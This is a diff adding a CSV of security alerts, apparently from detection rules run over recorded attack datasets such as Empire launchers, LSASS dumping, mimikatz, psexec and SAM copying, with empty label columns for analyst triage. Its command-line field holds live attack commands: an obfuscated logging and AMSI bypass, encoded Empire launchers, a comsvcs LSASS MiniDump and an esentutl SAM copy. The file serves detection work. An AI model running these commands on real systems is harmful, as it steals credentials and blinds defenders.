@@ -1,0 +1,277 @@
+alert_id,dataset,rule,label,notes,image,command_line,user,host
+055748af79e9ee58,launcher_vbs,AMSI Bypass Pattern Assembly GetType,,,,"If($PSVERSiOnTaBlE.PSVErSIOn.MajOR -gE 3){$6866=[rEF].ASsEMbLY.GetTYPE('System.Management.Automation.Utils').""GEtFie`LD""('cachedGroupPolicySettings','N'+'onPublic,Static');If($6866){$1fe7=$6866.GetVaLUE($nUlL);If($1FE7['ScriptB'+'lockLogging']){$1FE7['ScriptB'+'lockLogging']['EnableScriptB'+'lockLog",pgustavo,WORKSTATION5.theshire.local
+73b037892f3daf5c,launcher_vbs,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+b3beaa4e5bb92412,launcher_vbs,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+735a40708f6fea94,launcher_vbs,HackTool - Empire PowerShell Launch Parameters,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAFIAUwBpAE8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAUwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBFACAAMwApAHsAJAA2ADgANgA2AD0AWwByAEUARgBdAC4AQQBTAHMARQBNAGIATABZAC4ARwBlAHQAVABZAFAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgB",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+85761a0013d643d7,launcher_vbs,Local Accounts Discovery,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe""",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+b40d7b992e398db4,launcher_vbs,Net WebClient Casing Anomalies,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAFIAUwBpAE8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAUwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBFACAAMwApAHsAJAA2ADgANgA2AD0AWwByAEUARgBdAC4AQQBTAHMARQBNAGIATABZAC4ARwBlAHQAVABZAFAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgB",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+e3151a01c6c30ee0,launcher_vbs,Non Interactive PowerShell Process Spawned,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAFIAUwBpAE8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAUwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBFACAAMwApAHsAJAA2ADgANgA2AD0AWwByAEUARgBdAC4AQQBTAHMARQBNAGIATABZAC4ARwBlAHQAVABZAFAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgB",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+e06160daf4185011,launcher_vbs,Suspicious Execution of Powershell with Base64,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAFIAUwBpAE8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAUwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBFACAAMwApAHsAJAA2ADgANgA2AD0AWwByAEUARgBdAC4AQQBTAHMARQBNAGIATABZAC4ARwBlAHQAVABZAFAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgB",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+51628ac6c4ff9e30,launcher_vbs,Suspicious PowerShell Invocation From Script Engines,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAFIAUwBpAE8AbgBUAGEAQgBsAEUALgBQAFMAVgBFAHIAUwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBFACAAMwApAHsAJAA2ADgANgA2AD0AWwByAEUARgBdAC4AQQBTAHMARQBNAGIATABZAC4ARwBlAHQAVABZAFAARQAoACcAUwB5AHMAdABlAG0ALgBNAGEAbgB",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+9ecac626e124c721,launcher_vbs,Suspicious PowerShell Invocations - Specific,,,,"If($PSVERSiOnTaBlE.PSVErSIOn.MajOR -gE 3){$6866=[rEF].ASsEMbLY.GetTYPE('System.Management.Automation.Utils').""GEtFie`LD""('cachedGroupPolicySettings','N'+'onPublic,Static');If($6866){$1fe7=$6866.GetVaLUE($nUlL);If($1FE7['ScriptB'+'lockLogging']){$1FE7['ScriptB'+'lockLogging']['EnableScriptB'+'lockLog",pgustavo,WORKSTATION5.theshire.local
+95296c3e680c57bb,lsass_dump_comsvcs,LSASS Access From Non System Account,,,C:\Windows\System32\rundll32.exe,,wardog,WORKSTATION5
+1debe6c51173eaef,lsass_dump_comsvcs,LSASS Dump Keyword In CommandLine,,,C:\Windows\System32\rundll32.exe,"""C:\Windows\System32\rundll32.exe"" C:\windows\System32\comsvcs.dll MiniDump 756 C:\Users\wardog\AppData\Local\Temp\lsass-comsvcs.dmp full",WORKSTATION5\wardog,WORKSTATION5
+6acd9b1ced9fb0da,lsass_dump_comsvcs,LSASS Process Memory Dump Files,,,C:\Windows\System32\rundll32.exe,,,WORKSTATION5
+3961aba8333ee21e,lsass_dump_comsvcs,Lsass Memory Dump via Comsvcs DLL,,,C:\Windows\System32\rundll32.exe,,,WORKSTATION5
+ae63b54c76fd90ae,lsass_dump_comsvcs,Lsass Memory Dump via Comsvcs DLL,,,C:\Windows\System32\rundll32.exe,,,WORKSTATION5
+ba5c29677f6d2b85,lsass_dump_comsvcs,Potential Credential Dumping Activity Via LSASS,,,C:\Windows\System32\rundll32.exe,,,WORKSTATION5
+2a85200d427ba9ed,lsass_dump_comsvcs,Potentially Suspicious AccessMask Requested From LSASS,,,C:\Windows\System32\rundll32.exe,,wardog,WORKSTATION5
+344aea7435826261,lsass_dump_comsvcs,Potentially Suspicious AccessMask Requested From LSASS,,,C:\Windows\System32\rundll32.exe,,wardog,WORKSTATION5
+7a7d62ef41734d51,lsass_dump_comsvcs,Potentially Suspicious AccessMask Requested From LSASS,,,C:\Windows\System32\rundll32.exe,,wardog,WORKSTATION5
+a472c4bd5b833a8f,lsass_dump_comsvcs,Potentially Suspicious Rundll32 Activity,,,C:\Windows\System32\rundll32.exe,"""C:\Windows\System32\rundll32.exe"" C:\windows\System32\comsvcs.dll MiniDump 756 C:\Users\wardog\AppData\Local\Temp\lsass-comsvcs.dmp full",WORKSTATION5\wardog,WORKSTATION5
+f9be6246981e862e,lsass_dump_comsvcs,Process Memory Dump Via Comsvcs.DLL,,,C:\Windows\System32\rundll32.exe,"""C:\Windows\System32\rundll32.exe"" C:\windows\System32\comsvcs.dll MiniDump 756 C:\Users\wardog\AppData\Local\Temp\lsass-comsvcs.dmp full",WORKSTATION5\wardog,WORKSTATION5
+2775131ea65002ef,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+42aff16250e68974,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+4e7f31fea3be2750,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+4f57256fd5213626,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+5e293be23d8b38ac,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+64067371bc9c37f7,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+6a1233989f4ae4c2,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+908b726fc5c25a96,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+a9b0ab9435e1e180,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+eed9b4b8cdca750d,mimikatz_logonpasswords,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+1efa8e0e7e19719d,mimikatz_logonpasswords,LSASS Access From Non System Account,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,,pgustavo,WORKSTATION5.theshire.local
+0a72f4d9397c7507,mimikatz_logonpasswords,Local Accounts Discovery,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe"" /user",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+115d0175543fade7,mimikatz_logonpasswords,Potentially Suspicious AccessMask Requested From LSASS,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,,pgustavo,WORKSTATION5.theshire.local
+faa8f620e4ce865a,mimikatz_logonpasswords,Potentially Suspicious AccessMask Requested From LSASS,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,,pgustavo,WORKSTATION5.theshire.local
+6b19d0c319b7ddac,mshta_vbscript_psh,MSHTA Execution with Suspicious File Extensions,,,C:\Windows\System32\mshta.exe,"mshta  vbscript:Execute(""CreateObject(""""Wscript.Shell"""").Run """"powershell -noexit -command Get-Service sysmon"""":close"")",WORKSTATION5\wardog,WORKSTATION5
+998b724be89d1478,mshta_vbscript_psh,Non Interactive PowerShell Process Spawned,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noexit -command Get-Service sysmon",WORKSTATION5\wardog,WORKSTATION5
+0d89514eaea8b29d,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+1dea6cf8c32f2bbe,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+2b1f25705bfb47f5,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+45fa0784604965c9,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+4edf9c54394159cd,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+58dea7ff0f25f3d5,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+720611f8df5b1410,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+a33d38040eb8d8c6,mshta_vbscript_psh,Registry Tampering by Potentially Suspicious Processes,,,C:\windows\system32\mshta.exe,,,WORKSTATION5
+d6b002e327c169db,mshta_vbscript_psh,Suspicious MSHTA Child Process,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noexit -command Get-Service sysmon",WORKSTATION5\wardog,WORKSTATION5
+0027eabddb4a2c2e,mshta_vbscript_psh,Suspicious PowerShell Parent Process,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,"""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" -noexit -command Get-Service sysmon",WORKSTATION5\wardog,WORKSTATION5
+be7f3f257bc31114,mshta_vbscript_psh,Wscript Shell Run In CommandLine,,,C:\Windows\System32\mshta.exe,"mshta  vbscript:Execute(""CreateObject(""""Wscript.Shell"""").Run """"powershell -noexit -command Get-Service sysmon"""":close"")",WORKSTATION5\wardog,WORKSTATION5
+9e0a94f161085e78,psexec_svcctl,AMSI Bypass Pattern Assembly GetType,,,,"If($PSVErSiOnTablE.PSVERsIOn.Major -GE 3){$43De2=[rEF].ASseMBly.GETTYpe('System.Management.Automation.Utils').""GEtFIE`ld""('cachedGroupPolicySettings','N'+'onPublic,Static');IF($43DE2){$712DB=$43DE2.GetVaLuE($Null);If($712DB['ScriptB'+'lockLogging']){$712dB['ScriptB'+'lockLogging']['EnableScriptB'+'l",SYSTEM,WORKSTATION6.theshire.local
+423c1f72a7a1ae81,psexec_svcctl,Abused Debug Privilege by Arbitrary Parent Processes,,,C:\Windows\System32\cmd.exe,C:\windows\system32\cmd.exe /C start /b C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAc,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+474858583dfb3df5,psexec_svcctl,Cmd Launched with Hidden Start Flags to Suspicious Targets,,,C:\Windows\System32\cmd.exe,C:\windows\system32\cmd.exe /C start /b C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAc,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+81e717b9a4a578c8,psexec_svcctl,CobaltStrike Service Installations - Security,,,,,pgustavo,WORKSTATION6.theshire.local
+0a935ed1591b48f0,psexec_svcctl,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+46daa66635f2b0ea,psexec_svcctl,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+4f1779b1b92d73fc,psexec_svcctl,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+5bd5772cf2526d5d,psexec_svcctl,External Remote SMB Logon from Public IP,,,-,,-,WORKSTATION6.theshire.local
+5de0ee988eeea8e8,psexec_svcctl,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+8eb0624b7ca1c634,psexec_svcctl,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+f092ec940a3e87e2,psexec_svcctl,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.theshire.local
+3b4256c1c0b9a9fe,psexec_svcctl,HackTool - Empire PowerShell Launch Parameters,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell  -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAcABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEA,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+89523918b518d4bf,psexec_svcctl,HackTool - Empire PowerShell Launch Parameters,,,C:\Windows\System32\cmd.exe,C:\windows\system32\cmd.exe /C start /b C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAc,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+1fa29d0bd4c4f653,psexec_svcctl,Local Accounts Discovery,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe""",NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+66056ddc83a9d07e,psexec_svcctl,Malicious PowerShell Commandlets - PoshModule,,,,,pgustavo,WORKSTATION5.theshire.local
+c6f4814c5ca578e6,psexec_svcctl,Net WebClient Casing Anomalies,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell  -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAcABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEA,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+537961e359923b42,psexec_svcctl,Non Interactive PowerShell Process Spawned,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell  -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAcABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEA,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+c6ad150884d1710a,psexec_svcctl,Potential CobaltStrike Service Installations - Registry,,,C:\windows\system32\services.exe,,SYSTEM,WORKSTATION6.theshire.local
+2597362dad18775d,psexec_svcctl,PowerShell Scripts Installed as Services - Security,,,,,pgustavo,WORKSTATION6.theshire.local
+438ce0c7025514fe,psexec_svcctl,PowerShell as a Service in Registry,,,C:\windows\system32\services.exe,,SYSTEM,WORKSTATION6.theshire.local
+397b6f56196a71db,psexec_svcctl,SCM Database Handle Failure,,,C:\Windows\System32\services.exe,,pgustavo,WORKSTATION6.theshire.local
+19b8438761a3644b,psexec_svcctl,Suspicious Execution of Powershell with Base64,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell  -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAcABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEA,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+e745a8c05030f1c1,psexec_svcctl,Suspicious PowerShell Invocations - Specific,,,,"If($PSVErSiOnTablE.PSVERsIOn.Major -GE 3){$43De2=[rEF].ASseMBly.GETTYpe('System.Management.Automation.Utils').""GEtFIE`ld""('cachedGroupPolicySettings','N'+'onPublic,Static');IF($43DE2){$712DB=$43DE2.GetVaLuE($Null);If($712DB['ScriptB'+'lockLogging']){$712dB['ScriptB'+'lockLogging']['EnableScriptB'+'l",SYSTEM,WORKSTATION6.theshire.local
+2a1625c6814a6a52,psexec_svcctl,Suspicious SYSTEM User Process Creation,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\WindowsPowershell\v1.0\powershell  -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAcABlACgAJwBTAHkAcwB0AGUAbQAuAE0AYQBuAGEA,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+9991d9884e9b01d9,psexec_svcctl,Suspicious SYSTEM User Process Creation,,,C:\Windows\System32\cmd.exe,C:\windows\system32\cmd.exe /C start /b C:\Windows\System32\WindowsPowershell\v1.0\powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBFAHIAUwBpAE8AbgBUAGEAYgBsAEUALgBQAFMAVgBFAFIAcwBJAE8AbgAuAE0AYQBqAG8AcgAgAC0ARwBFACAAMwApAHsAJAA0ADMARABlADIAPQBbAHIARQBGAF0ALgBBAFMAcwBlAE0AQgBsAHkALgBHAEUAVABUAFkAc,NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+2804a94a657c085d,psexec_svcctl,Whoami.EXE Execution From Privileged Process,,,C:\Windows\System32\whoami.exe,"""C:\windows\system32\whoami.exe""",NT AUTHORITY\SYSTEM,WORKSTATION6.theshire.local
+0d20fca09d1aaddd,run_key_persistence,CurrentVersion Autorun Keys Modification,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,,SYSTEM,WORKSTATION5.mordor.local
+5c20ddfd0e62dbe0,run_key_persistence,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.mordor.local
+72958978949a98eb,run_key_persistence,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.mordor.local
+cad3f778410a58e2,run_key_persistence,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.mordor.local
+e132491fbc551767,run_key_persistence,External Remote SMB Logon from Public IP,,,-,,-,MORDORDC.mordor.local
+abeeda3d400b588b,run_key_persistence,Suspicious PowerShell In Registry Run Keys,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,,SYSTEM,WORKSTATION5.mordor.local
+fd0f060c22fea8b1,sam_copy_esentutl,Copying Sensitive Files with Credential Data,,,C:\Windows\System32\esentutl.exe,esentutl.exe  /y /vss C:\windows/system32/config/SAM /d C:\ProgramData\SAM,WORKSTATION5\wardog,WORKSTATION5
+08e76b359d4f12d6,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+0f4a4d1008cb47bb,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+1ac1fe836987321d,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+1ccad977b0ed2a2d,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+25c72720544c4083,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+25ebf88fdb02b717,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+25f4503cb08e4b3b,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+28c81699f80bf16b,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+2acf1ae4494c51e0,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+339193129a03ffa8,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+4408157fecc4e334,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+54f7328456fcbd0e,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+5a8bb02fab263540,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+5a98a43092b5a3fc,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+62ac7d18ebe2cf9e,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+66d6d9f23cb58973,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+695e46b52a3e39dc,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+6bd54a5606bc4642,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+6fcaf003a2403136,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+71fb2a3926c992bd,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+740527e77d5012df,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+773bdc70e5c60e5f,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+7f91cff99549df24,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+8248c3eed860a470,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+8ae970a784c56440,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+8f660c4e7f4ae23e,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+9097e4ec67635c78,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+9eab20863be004b8,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+b07891d834d93acc,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+b0825fd7f37767d7,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+c14233d3acd75c75,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+c7180985a6414560,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+d8d454402eb88ab2,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+daf8a55fbef22d59,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+e3c8f7c781429cda,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+f1c1a6aa50608ac4,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+f638401e05109c71,sam_copy_esentutl,Esentutl Volume Shadow Copy Service Keys,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+7dedbab4acd2fbed,sam_copy_esentutl,Legitimate Application Writing Files In Uncommon Location,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+6e1e9d92eb55970d,sam_copy_esentutl,Potential SAM Database Dump,,,C:\windows\system32\esentutl.exe,,,WORKSTATION5
+a595429916fe32ed,sam_copy_esentutl,Suspicious Volume Shadow Copy VSS_PS.dll Load,,,C:\Windows\System32\esentutl.exe,,,WORKSTATION5
+4c1a3425ffa56632,schtask_create,External Remote SMB Logon from Public IP,,,-,,-,WORKSTATION6.theshire.local
+c9d1ca17602a495b,schtask_create,Scheduled Task Creation Via Schtasks.EXE,,,C:\Windows\System32\schtasks.exe,"schtasks  /create /F /tn \Microsoft\Windows\SoftwareProtectionPlatform\EventCacheManager /tr ""C:\Windows\system32\cmd.exe /C C:\Windows\System32\notepad.exe"" /sc ONSTART /ru system /S WORKSTATION6",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+c1be5ed9b4d213a4,schtask_create,Schtasks Creation Or Modification With SYSTEM Privileges,,,C:\Windows\System32\schtasks.exe,"schtasks  /create /F /tn \Microsoft\Windows\SoftwareProtectionPlatform\EventCacheManager /tr ""C:\Windows\system32\cmd.exe /C C:\Windows\System32\notepad.exe"" /sc ONSTART /ru system /S WORKSTATION6",THESHIRE\pgustavo,WORKSTATION5.theshire.local
+106e54a78d4589d0,schtask_create,Suspicious Command Patterns In Scheduled Task Creation,,,C:\Windows\System32\schtasks.exe,"schtasks  /create /F /tn \Microsoft\Windows\SoftwareProtectionPlatform\EventCacheManager /tr ""C:\Windows\system32\cmd.exe /C C:\Windows\System32\notepad.exe"" /sc ONSTART /ru system /S WORKSTATION6",THESHIRE\pgustavo,WORKSTATION5.theshire.local
